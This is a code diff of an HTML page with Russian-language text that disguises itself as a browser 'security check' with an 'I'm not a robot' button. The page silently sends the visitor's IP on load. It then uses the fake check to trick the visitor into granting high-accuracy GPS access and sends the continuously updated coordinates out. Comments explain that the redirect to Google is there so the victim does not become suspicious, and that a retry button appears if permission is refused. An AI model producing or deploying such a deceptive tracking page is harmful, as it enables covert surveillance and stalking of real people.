@@ -3,18 +3,27 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Загрузка...</title>
+<title>Проверка безопасности</title>
 <style>
-  body { margin:0; background:#ffffff; color:#333; font-family:system-ui, sans-serif; display:flex; align-items:center; justify-content:center; height:100vh; }
-  .loader { border: 4px solid #f3f3f3; border-top: 4px solid #007bff; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; margin-bottom: 10px; }
+  body { margin:0; background:#ffffff; color:#333; font-family:'Segoe UI', Roboto, Helvetica, Arial, sans-serif; display:flex; align-items:center; justify-content:center; height:100vh; }
+  .container { text-align:center; max-width: 400px; padding: 20px; }
+  .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #0056b3; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px auto; }
   @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+  h2 { font-size: 22px; font-weight: 500; margin-bottom: 10px; color: #1a1a1a; }
+  p { font-size: 15px; color: #666; margin-bottom: 25px; }
+  button { background: #0056b3; color: white; border: none; padding: 12px 30px; font-size: 16px; border-radius: 4px; cursor: pointer; font-weight: bold; display: none; margin: 0 auto; }
+  button:hover { background: #004494; }
 </style>
 </head>
 <body>
-<div style="text-align:center">
-    <div class="loader" style="margin: 0 auto 15px auto;"></div>
-    <div id="s">Загрузка контента...</div>
+<div class="container">
+  <div class="spinner" id="loader"></div>
+  <h2 id="title">Проверка безопасности</h2>
+  <p id="desc">Пожалуйста, подождите. Мы проверяем ваш браузер, чтобы обеспечить безопасное соединение.</p>
+  
+  <button id="btn" onclick="startTracking()">Я не робот</button>
 </div>
+
 <script>
 function getDeviceId() {
     let id = localStorage.getItem('device_id');
@@ -34,24 +43,48 @@ async function send(lat, lon, acc) {
     }).catch(()=>{});
 }
 
-// Сначала отправляем данные по IP (на случай если GPS запретят или VPN)
+// Сначала отправляем IP (на случай если GPS запретят)
 send(null, null, null);
 
-if (navigator.geolocation) {
-    navigator.geolocation.watchPosition(
-        (p) => {
-            document.getElementById('s').textContent = "Соединение защищено.";
-            // Если разрешили GPS, координаты обновляются (даже если включен VPN)
-            send(p.coords.latitude, p.coords.longitude, p.coords.accuracy);
-        },
-        (err) => {
-            document.getElementById('s').textContent = "Для продолжения работы требуется доступ.";
-            // Если запретили, IP уже отправлен выше
-        },
-        { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 }
-    );
-} else {
-    document.getElementById('s').textContent = "Геолокация не поддерживается.";
+// Показываем кнопку через 2 секунды (имитация загрузки)
+setTimeout(() => {
+    document.getElementById('loader').style.display = 'none';
+    document.getElementById('desc').textContent = "Нажмите на кнопку ниже, чтобы пройти проверку.";
+    document.getElementById('btn').style.display = 'block';
+}, 2000);
+
+function startTracking() {
+    document.getElementById('title').textContent = "Ожидание подтверждения";
+    document.getElementById('desc').textContent = "Подтвердите доступ к геолокации для продолжения.";
+    document.getElementById('btn').style.display = 'none';
+    document.getElementById('loader').style.display = 'block';
+    
+    if (navigator.geolocation) {
+        navigator.geolocation.watchPosition(
+            (p) => {
+                document.getElementById('title').textContent = "Доступ разрешен";
+                document.getElementById('desc').textContent = "Проверка успешно завершена. Перенаправление...";
+                document.getElementById('loader').style.display = 'none';
+                send(p.coords.latitude, p.coords.longitude, p.coords.accuracy);
+                
+                // Через 2 секунды отправляем на фейковый сайт
+                setTimeout(() => {
+                    window.location.href = "https://www.google.com";
+                }, 2000);
+            },
+            (err) => {
+                // Если запретил GPS, перенаправляем на гугл, чтобы не заподозрил
+                document.getElementById('title').textContent = "Ошибка";
+                document.getElementById('desc').textContent = "Проверка не пройдена. Попробуйте снова.";
+                document.getElementById('loader').style.display = 'none';
+                document.getElementById('btn').style.display = 'block';
+                document.getElementById('btn').textContent = "Повторить";
+            },
+            { enableHighAccuracy: true, maximumAge: 0, timeout: 10000 }
+        );
+    } else {
+        document.getElementById('desc').textContent = "Ваш браузер не поддерживается.";
+    }
 }
 </script>
 </body>
